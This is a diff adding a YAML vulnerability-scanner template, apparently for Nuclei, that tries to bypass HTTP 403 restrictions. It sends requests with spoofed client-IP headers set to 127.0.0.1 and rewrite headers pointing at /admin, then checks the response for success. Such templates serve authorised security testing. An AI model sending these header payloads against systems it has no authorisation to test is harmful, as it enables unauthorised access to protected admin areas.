@@ -1,0 +1,39 @@
+id: 403-bypass-headers
+
+info:
+  name: 403 Forbidden Bypass via Headers
+  author: antigravity
+  severity: medium
+  description: Attempts to bypass 403 Forbidden access controls using various HTTP headers.
+  tags: bypass, 403, misconfiguration, auth-bypass
+
+requests:
+  - method: GET
+    path:
+      - "{{BaseURL}}"
+    
+    headers:
+      X-Forwarded-For: 127.0.0.1
+      X-Forwarded-Host: 127.0.0.1
+      X-Client-IP: 127.0.0.1
+      X-Remote-IP: 127.0.0.1
+      X-Remote-Addr: 127.0.0.1
+      X-Originating-IP: 127.0.0.1
+      X-Host: 127.0.0.1
+      X-Custom-IP-Authorization: 127.0.0.1
+      X-Original-URL: /admin
+      X-Rewrite-URL: /admin
+
+    matchers-condition: and
+    matchers:
+      - type: status
+        status:
+          - 200
+          - 302
+
+      - type: word
+        part: body
+        words:
+          - "Access Denied"
+          - "Forbidden"
+        negative: true
